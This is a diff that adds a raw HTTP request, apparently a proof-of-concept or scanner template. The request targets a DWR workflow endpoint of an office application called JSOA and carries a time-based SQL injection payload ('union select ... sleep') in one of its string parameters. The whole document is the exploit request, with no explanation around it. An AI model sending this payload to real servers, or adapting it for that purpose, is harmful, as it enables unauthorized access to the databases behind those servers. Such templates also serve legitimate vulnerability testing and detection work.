@@ -1,0 +1,11 @@
+POST /jsoa/workflow/dwr/exec/workflowSync.getUserStatusByRole.dwr HTTP/1.1
+Host: 
+Content-Type: text/plain
+
+callCount=1
+c0-scriptName=workflowSync
+c0-methodName=getUserStatusByRole
+c0-id=9324_1732196948390
+c0-param0=string:1111
+c0-param1=string:1111 union select 3,sleep(0)#
+xml=true
